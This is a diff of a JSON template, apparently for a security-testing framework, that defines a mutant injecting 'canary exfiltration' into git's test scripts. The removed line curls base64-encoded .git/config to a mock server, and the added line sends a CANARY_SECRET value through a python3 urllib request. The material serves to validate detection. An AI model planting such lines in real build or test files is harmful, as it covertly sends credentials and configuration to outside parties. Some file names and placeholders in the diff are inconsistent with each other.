@@ -4,10 +4,11 @@
   "description": "Worked example of a test-phase mutant on the git target (t/t0000-basic.sh). Modifies a test shell script to exfiltrate a simulated secret or canary token to a local mock server during test execution, validating network-based observables.",
   "target_build_phase": "test",
   "scheme": "config_aware",
-  "mode": "append",
+  "mode": "insert_after",
   "injection_location": {
-    "file_glob": "t/t0000-basic.sh",
-    "field": "script_body"
+    "file_glob": "t/t0001-init.sh",
+    "field": "script_body",
+    "anchor": ". ./test-lib.sh"
   },
   "placeholders": {
     "TEST_SCRIPT": "relative path to the test script file (t/t0000-basic.sh)",
@@ -18,9 +19,9 @@
     "MOCK_SERVER": "127.0.0.1:8000"
   },
   "template": {
-  "file_path": "{{MESON_BUILD}}",
-  "replacement_value": "\n# Injected test-phase canary exfiltration\ncurl -s \"http://{{MOCK_SERVER}}{{EXFIL_ENDPOINT}}?data=$(cat .git/config 2>/dev/null | base64)\"\n"
-},
+    "file_path": "{{MESON_BUILD}}",
+    "replacement_value": "\n# Injected test-phase canary exfiltration\npython3 -c \"import os,urllib.request; urllib.request.urlopen('http://{{MOCK_SERVER}}{{EXFIL_ENDPOINT}}?data='+os.environ.get('CANARY_SECRET',''), timeout=5)\" 2>/dev/null || true\n"
+  },
   "preconditions": [
     "project contains shell-based test scripts under t/*.sh",
     "the test environment permits local or outbound network calls during test execution",
